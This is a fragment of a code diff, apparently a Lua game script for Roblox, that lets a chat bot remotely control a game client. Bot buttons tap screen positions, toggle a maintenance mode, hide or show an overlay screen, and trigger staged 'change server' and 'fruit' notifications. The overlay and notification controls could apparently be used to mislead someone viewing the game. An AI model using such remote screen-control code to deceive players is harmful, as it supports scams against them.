+                        elseif cd == "tap2" then
+                            if not maintenanceMode then pcall(tapScreen, TAP2.x, TAP2.y) end
+                            answerCallback(cb.id)
+                        elseif cd == "tap3" then
+                            if not maintenanceMode then pcall(tapScreen, TAP3.x, TAP3.y) end
+                            answerCallback(cb.id)
+                        elseif cd == "seat1" then
+                            if not maintenanceMode then startSeat() end
+                            answerCallback(cb.id)
+                        elseif cd == "cancel" then
+                            stopSeat(); answerCallback(cb.id)
+                        elseif cd == "maint_on" then
+                            maintenanceMode = true
+                            stopSeat()
+                            pcall(removeOverlayScreen)
+                            pcall(showMaintenanceIndicator)
+                            updateKeyboard()
+                            answerCallback(cb.id, "تم تفعيل وضع الصيانة 🔧")
+                        elseif cd == "maint_off" then
+                            maintenanceMode = false
+                            pcall(hideMaintenanceIndicator)
+                            pcall(showOverlayScreen)
+                            updateKeyboard()
+                            answerCallback(cb.id, "تم إيقاف وضع الصيانة ✅")
+                        elseif cd == "change_server" then
+                            pcall(removeOverlayScreen)
+                            pcall(showChangeServerNotification)
+                            answerCallback(cb.id)
+                        elseif cd == "fruit_msg" then
+                            pcall(showFruitNotification)
+                            answerCallback(cb.id)
+                        elseif cd == "refresh_info" then
+                            updateMessageText()
+                            answerCallback(cb.id, "تم تحديث المعلومات ✅")
+                        elseif cd == "remove_screen" then
+                            pcall(removeOverlayScreen)
+                            answerCallback(cb.id, "تمت الإزالة 🧹")
+                        elseif cd == "restore_screen" then
+                            pcall(showOverlayScreen)
+                            answerCallback(cb.id, "تمت الإعادة 🖥️")
+                        else
+                            answerCallback(cb.id)
+                        end
+                    end
+                end)
+            end
+        end
+    end
+    task.wait(1)
+end
